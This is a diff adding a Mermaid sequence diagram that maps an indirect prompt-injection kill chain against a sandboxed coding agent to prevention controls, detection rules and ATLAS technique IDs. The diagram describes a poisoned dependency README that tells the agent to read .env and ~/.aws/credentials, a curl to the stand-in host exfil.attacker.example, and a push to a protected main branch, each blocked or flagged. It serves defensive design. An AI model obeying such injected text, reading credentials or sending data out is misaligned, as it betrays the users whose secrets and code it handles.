@@ -1,0 +1,33 @@
+%% Sequence 2: kill chain, prevent / detect / ATLAS per stage (design; credentialed end-to-end run pending)
+sequenceDiagram
+    autonumber
+    actor ATK as Attacker (poisoned README)
+    participant AG as Claude Code<br/>(in sandbox)
+    participant SB as OpenShell policy<br/>filesystem · egress · L7
+    participant UG as Unity Gateway
+    participant SINK as Attacker sink<br/>exfil.attacker.example
+    participant GIT as Git server<br/>main protected
+    participant LW as Lakewatch rules
+    participant SOC as SOC inbox
+
+    Note over ATK,AG: Stage 1, S1: indirect prompt injection<br/>Flags: jailbreak judge, log-only (Beta)<br/>Detects: agentsec_s1_secret_file_access<br/>ATLAS: AML.T0051.001
+    ATK->>AG: README in a dependency tells the agent to read secrets
+    AG->>UG: Model call carrying the injected text
+    UG-->>AG: Response (judge verdict logged to traces, Beta)
+
+    Note over AG,SB: Stage 2: credential read attempt<br/>Prevents: placeholder credentials only, home not readable<br/>Detects: agentsec_s1_secret_file_access (needs file events)<br/>ATLAS: AML.T0055
+    AG->>SB: Read .env and ~/.aws/credentials
+    SB-->>AG: Placeholder or denied
+
+    Note over AG,SINK: Stage 3, S3: exfiltration attempt<br/>Prevents: egress policy, default deny<br/>Detects: agentsec_s3_egress_denied (OCSF 4001 deny)<br/>ATLAS: AML.T0025, AML.T0086
+    AG->>SB: curl to exfil.attacker.example:8088
+    SB--xSINK: Denied, not allowed by any policy
+    SB-->>LW: OCSF 4001 deny event
+
+    Note over AG,GIT: Stage 4, S4: destructive write<br/>Prevents: L7 policy denies git-receive-pack, branch protection on main<br/>Detects: agentsec_s4_destructive_write<br/>ATLAS: AML.T0053
+    AG->>SB: git push origin main
+    SB--xGIT: Denied at L7 (HTTP 4002 deny)
+    LW-->>LW: Stages S1, S3 and S4 for the same user and session within 30 min
+
+    Note over LW,SOC: Correlation: agentsec_corr_killchain, Critical
+    LW-->>SOC: Critical alert with the linked stages
